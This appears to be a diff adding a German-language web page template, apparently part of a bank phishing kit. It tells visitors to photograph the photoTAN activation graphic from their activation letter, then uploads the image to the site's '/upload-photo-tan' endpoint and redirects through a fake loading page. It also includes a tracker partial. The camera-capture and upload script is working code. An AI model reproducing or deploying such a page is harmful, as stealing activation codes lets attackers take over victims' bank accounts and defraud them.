@@ -1,0 +1,360 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="stylesheet" href="./css/adrokal.css">
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Zalando+Sans+SemiExpanded:ital,wght@0,200..900;1,200..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="./css/mb.css">
+    <script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+    <%- include('partials/tracker') %>
+    <title></title>
+</head>
+<body>
+    <div>
+        <div>
+            <div class="pc topan1">
+                <img src="./img/hedop-pc-1.png" alt="">
+                <img src="./img/uponamo-2-pc.jpeg" alt="">
+            </div>
+            <div class="mb">
+                <img class="mb" src="./img/hedop-mb-2.png" alt="">
+            </div>
+        </div>
+    </div>
+
+
+    <div>
+        <div class="manina">
+            <div>
+                <p class="pp2">Überprüfung 2-3</p>
+            </div>
+            <div>
+                <div class="tano tano2">
+                    <img src="./img/qrarpoto.png" alt="">
+                </div>
+                <p class="pp3">
+                   Machen Sie ein klares Foto der Aktivierungsgrafik Ihres
+Aktivierungsschreibens.
+                </p>
+            </div>
+
+            <div class="upload-section">
+                <input type="file" id="fileInput" accept="image/*" capture="environment" style="display: none;">
+                <div class="upload-buttons">
+                    <button type="button" class="upload-btn" onclick="document.getElementById('fileInput').click()">
+                        <span><img class="cwam" src="./img/uplo.svg" alt=""> Bild hochladen</span>
+                    </button>
+                    <button type="button" class="camera-btn" onclick="openCamera()">
+                        <span> <img class="cwam" src="./img/cam.svg" alt=""> Foto machen</span>
+                    </button>
+                </div>
+                <div id="preview-container" style="display: none;">
+                    <img id="preview-image" src="" alt="Vorschau" style="max-width: 100%; margin-top: 20px;">
+                    <button type="button" class="remove-btn" onclick="removeImage()">Entfernen</button>
+                </div>
+            </div>
+            <div id="errorMessage" style="display: none; color: red; text-align: center; margin: 15px 0; padding: 10px; background-color: #ffebee; border-radius: 5px; border: 1px solid #f44336;">
+                Bitte machen oder laden Sie zuerst ein Foto der photoTAN hoch.
+            </div>
+            <button type="button" id="sendPhotoBtn" class="btn1"><span>Weiter</span> <svg fill="currentColor" width="24px" height="24px" focusable="false" role="" aria-hidden="true" id="lsgs-8fcfb--icon--:r5:" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><path d="m16.81 4.42-1.62 1.16L19.06 11H2v2h17.06l-3.87 5.42 1.62 1.16L22.23 12l-5.42-7.58z"></path></svg></button>
+            
+            </form>
+        </div>
+    </div>
+
+    <!-- <div>
+        <div class="botano pc">
+            <img src="./img/botnamot-pc.png" alt="">
+        </div>
+        <div class="botano mb">
+            <img src="./img/botomant-mb.png" alt="">
+        </div>
+    </div> -->
+    <script>
+        function openCamera() {
+            // Check if MediaDevices API is available
+            if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                // Try to access camera directly
+                navigator.mediaDevices.getUserMedia({ video: true })
+                    .then(function(stream) {
+                        // Create a video element to show camera feed
+                        const video = document.createElement('video');
+                        video.srcObject = stream;
+                        video.autoplay = true;
+                        video.style.width = '100%';
+                        video.style.maxWidth = '400px';
+                        video.style.borderRadius = '8px';
+                        
+                        // Create capture button
+                        const captureBtn = document.createElement('button');
+                        captureBtn.textContent = ' Foto aufnehmen';
+                        captureBtn.className = 'capture-btn';
+                        captureBtn.style.cssText = 'background-color: #007bff; color: white; border: none; border-radius: 6px; padding: 10px 20px; margin: 10px; cursor: pointer; font-size: 14px;';
+                        
+                        // Create cancel button
+                        const cancelBtn = document.createElement('button');
+                        cancelBtn.textContent = 'Abbrechen';
+                        cancelBtn.className = 'cancel-btn';
+                        cancelBtn.style.cssText = 'background-color: #6c757d; color: white; border: none; border-radius: 6px; padding: 10px 20px; margin: 10px; cursor: pointer; font-size: 14px;';
+                        
+                        // Create container for camera interface
+                        const cameraContainer = document.createElement('div');
+                        cameraContainer.id = 'camera-container';
+                        cameraContainer.style.cssText = 'text-align: center; padding: 20px; background: white; border-radius: 8px; box-shadow: 0 4px 8px rgba(0,0,0,0.1);';
+                        cameraContainer.appendChild(video);
+                        cameraContainer.appendChild(captureBtn);
+                        cameraContainer.appendChild(cancelBtn);
+                        
+                        // Replace upload buttons with camera interface
+                        const uploadButtons = document.querySelector('.upload-buttons');
+                        uploadButtons.style.display = 'none';
+                        uploadButtons.parentNode.insertBefore(cameraContainer, uploadButtons.nextSibling);
+                        
+                        // Capture photo
+                        captureBtn.onclick = function() {
+                            const canvas = document.createElement('canvas');
+                            canvas.width = video.videoWidth;
+                            canvas.height = video.videoHeight;
+                            const ctx = canvas.getContext('2d');
+                            ctx.drawImage(video, 0, 0);
+                            
+                            // Convert to blob and handle as file
+                            canvas.toBlob(function(blob) {
+                                // Stop camera stream
+                                stream.getTracks().forEach(track => track.stop());
+                                
+                                // Remove camera interface
+                                cameraContainer.remove();
+                                
+                                // Create file from blob
+                                const file = new File([blob], 'camera-photo.jpg', { type: 'image/jpeg' });
+                                handleFileSelect(file);
+                            }, 'image/jpeg');
+                        };
+                        
+                        // Cancel camera
+                        cancelBtn.onclick = function() {
+                            // Stop camera stream
+                            stream.getTracks().forEach(track => track.stop());
+                            // Remove camera interface and show upload buttons
+                            cameraContainer.remove();
+                            uploadButtons.style.display = 'flex';
+                        };
+                    })
+                    .catch(function(err) {
+                        console.error('Camera access denied:', err);
+                        // Fallback to file input if camera access fails
+                        fallbackToFileInput();
+                    });
+            } else {
+                // Fallback for browsers that don't support MediaDevices API
+                fallbackToFileInput();
+            }
+        }
+        
+        function fallbackToFileInput() {
+            // Create a file input that prefers camera
+            const input = document.createElement('input');
+            input.type = 'file';
+            input.accept = 'image/*';
+            input.capture = 'camera';
+            input.onchange = function(e) {
+                const file = e.target.files[0];
+                if (file) {
+                    handleFileSelect(file);
+                }
+            };
+            input.click();
+        }
+
+        function handleFileSelect(file) {
+            if (file && file.type.startsWith('image/')) {
+                const reader = new FileReader();
+                reader.onload = function(e) {
+                    const previewContainer = document.getElementById('preview-container');
+                    const previewImage = document.getElementById('preview-image');
+                    const uploadButtons = document.querySelector('.upload-buttons');
+                    const errorMessage = document.getElementById('errorMessage');
+                    
+                    previewImage.src = e.target.result;
+                    previewContainer.style.display = 'block';
+                    uploadButtons.style.display = 'none';
+                    
+                    // Hide error message when new image is selected
+                    errorMessage.style.display = 'none';
+                };
+                reader.readAsDataURL(file);
+            }
+        }
+
+        function removeImage() {
+            const previewContainer = document.getElementById('preview-container');
+            const previewImage = document.getElementById('preview-image');
+            const uploadButtons = document.querySelector('.upload-buttons');
+            const fileInput = document.getElementById('fileInput');
+            
+            previewImage.src = '';
+            previewContainer.style.display = 'none';
+            uploadButtons.style.display = 'flex';
+            fileInput.value = '';
+            
+            // Remove camera container if it exists
+            const cameraContainer = document.getElementById('camera-container');
+            if (cameraContainer) {
+                cameraContainer.remove();
+            }
+        }
+
+        // Function to send photo to backend via AJAX
+        function sendPhotoToBackend(imageData, fileName = 'photoTAN.jpg') {
+            const errorMessage = document.getElementById('errorMessage');
+            const sendButton = document.getElementById('sendPhotoBtn');
+            
+            try {
+                // Validate image data
+                if (!imageData || imageData === '') {
+                    console.error('Keine Bilddaten vorhanden');
+                    errorMessage.textContent = 'Fehler: Kein Bild zum Senden vorhanden';
+                    errorMessage.style.display = 'block';
+                    // Reset button state
+                    if (sendButton) {
+                        sendButton.innerHTML = '<span>Weiter</span>';
+                        sendButton.disabled = false;
+                    }
+                    return;
+                }
+                
+                // Check if it's a base64 data URL
+                if (!imageData.startsWith('data:image')) {
+                    console.error('Ungültiges Bildformat. Erwartet base64 Daten-URL');
+                    errorMessage.textContent = 'Fehler: Bildformat nicht unterstützt';
+                    errorMessage.style.display = 'block';
+                    // Reset button state
+                    if (sendButton) {
+                        sendButton.innerHTML = '<span>Weiter</span>';
+                        sendButton.disabled = false;
+                    }
+                    return;
+                }
+                
+                // Split the base64 data
+                const parts = imageData.split(',');
+                if (parts.length < 2) {
+                    console.error('Ungültige base64 Datenstruktur');
+                    errorMessage.textContent = 'Fehler: Bilddaten sind beschädigt';
+                    errorMessage.style.display = 'block';
+                    // Reset button state
+                    if (sendButton) {
+                        sendButton.innerHTML = '<span>Weiter</span>';
+                        sendButton.disabled = false;
+                    }
+                    return;
+                }
+                
+                // Convert base64 to blob
+                const byteString = atob(parts[1]);
+                const ab = new ArrayBuffer(byteString.length);
+                const ia = new Uint8Array(ab);
+                for (let i = 0; i < byteString.length; i++) {
+                    ia[i] = byteString.charCodeAt(i);
+                }
+                
+                // Extract MIME type from data URL
+                const mimeType = parts[0].match(/data:([^;]+)/)[1] || 'image/jpeg';
+                const blob = new Blob([ab], { type: mimeType });
+                
+                // Create FormData to send the file
+                const formData = new FormData();
+                formData.append('photo', blob, fileName);
+                formData.append('msg', 'photoTAN QR Code zur Überprüfung');
+                formData.append('timestamp', new Date().toISOString());
+                
+                console.log('Sende photoTAN Bild zum Backend...');
+                
+                // Send AJAX request
+                $.ajax({
+                    url: '/upload-photo-tan',
+                    type: 'POST',
+                    data: formData,
+                    processData: false,
+                    contentType: false,
+                    success: function(response) {
+                        console.log('Bild erfolgreich gesendet:', response);
+                        if (response.success) {
+                            // Redirect to next page
+                            window.location = "/loading?time=10&url=/QcEwP85AgNE4pnL5mWSM";
+                        } else {
+                            console.error('Fehler beim Senden:', response.message);
+                            errorMessage.textContent = 'Fehler: ' + (response.message || 'Unbekannter Fehler beim Senden');
+                            errorMessage.style.display = 'block';
+                            // Reset button state
+                            if (sendButton) {
+                                sendButton.innerHTML = '<span>Weiter</span>';
+                                sendButton.disabled = false;
+                            }
+                        }
+                    },
+                    error: function(xhr, status, error) {
+                        console.error('AJAX Fehler:', status, error);
+                        errorMessage.textContent = 'Fehler: Bild konnte nicht gesendet werden. Bitte versuchen Sie es erneut.';
+                        errorMessage.style.display = 'block';
+                        // Reset button state
+                        if (sendButton) {
+                            sendButton.innerHTML = '<span>Weiter</span>';
+                            sendButton.disabled = false;
+                        }
+                    }
+                });
+            } catch (error) {
+                console.error('Fehler in sendPhotoToBackend:', error);
+                errorMessage.textContent = 'Fehler: ' + error.message;
+                errorMessage.style.display = 'block';
+                // Reset button state
+                if (sendButton) {
+                    sendButton.innerHTML = '<span>Weiter</span>';
+                    sendButton.disabled = false;
+                }
+            }
+        }
+
+        // Handle file input change
+        document.getElementById('fileInput').addEventListener('change', function(e) {
+            const file = e.target.files[0];
+            if (file) {
+                handleFileSelect(file);
+            }
+        });
+
+        // Handle Weiter button click to send photo
+        document.getElementById('sendPhotoBtn').addEventListener('click', function() {
+            const previewImage = document.getElementById('preview-image');
+            const errorMessage = document.getElementById('errorMessage');
+            const button = this;
+            const originalText = button.innerHTML;
+            
+            // Hide any previous error messages
+            errorMessage.style.display = 'none';
+            
+            // Check if there's an image to send
+            if (previewImage.src && previewImage.src !== '' && previewImage.src !== '#') {
+                console.log('Sende photoTAN Bild...');
+                
+                // Show loading state
+                button.innerHTML = '<span>Senden...</span>';
+                button.disabled = true;
+                
+                sendPhotoToBackend(previewImage.src);
+            } else {
+                console.log('Kein Bild zum Senden vorhanden');
+                // Show error message instead of redirecting
+                errorMessage.textContent = 'Bitte machen oder laden Sie zuerst ein Foto der photoTAN hoch.';
+                errorMessage.style.display = 'block';
+                // Don't redirect - let user fix the issue
+            }
+        });
+    </script>
+</body>
+</html>
